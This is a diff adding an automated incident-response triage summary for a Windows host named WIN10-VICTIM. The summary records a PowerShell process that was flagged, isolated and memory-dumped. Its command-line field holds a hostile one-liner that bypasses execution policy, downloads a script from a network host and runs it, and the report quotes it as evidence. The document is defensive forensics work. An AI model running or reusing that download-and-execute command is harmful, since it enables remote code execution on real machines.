@@ -1,0 +1,19 @@
+﻿AutoDFIR Live Triage Summary
+===========================
+Case ID          : Case_WIN10-VICTIM_20261219_172157
+Timestamp (Local): 2026-12-19 17:22:01 +07:00
+Timestamp (UTC)  : 2026-12-19T10:22:01Z
+Hostname         : WIN10-VICTIM
+Agent Name       : WIN10-VICTIM
+SOC Server IP    : 192.168.99.10
+Rule ID          : 100300
+Rule Description : AutoDFIR Cross-Correlation: Suspicious host activity (C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe, PID: 8888) correlated with Suricata NIDS alert on WIN10-VICTIM
+Target PID       : 8888
+Target Image     : C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+Target CmdLine   : \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -Command \"Invoke-WebRequest -Uri http://10.0.2.2:8080/kc.ps1 -UseBasicParsing | Out-Null; &amp; C:\\DFIR_Staging\\kc.ps1\"
+Containment      : ISOLATED_ALLOW_192.168.99.10
+ProcDump Status  : SUCCESS (239351694 bytes, exit=1)
+Process Count    : 123
+TCP Conn Count   : 85
+Prefetch Copied  : 20
+Warnings         : None
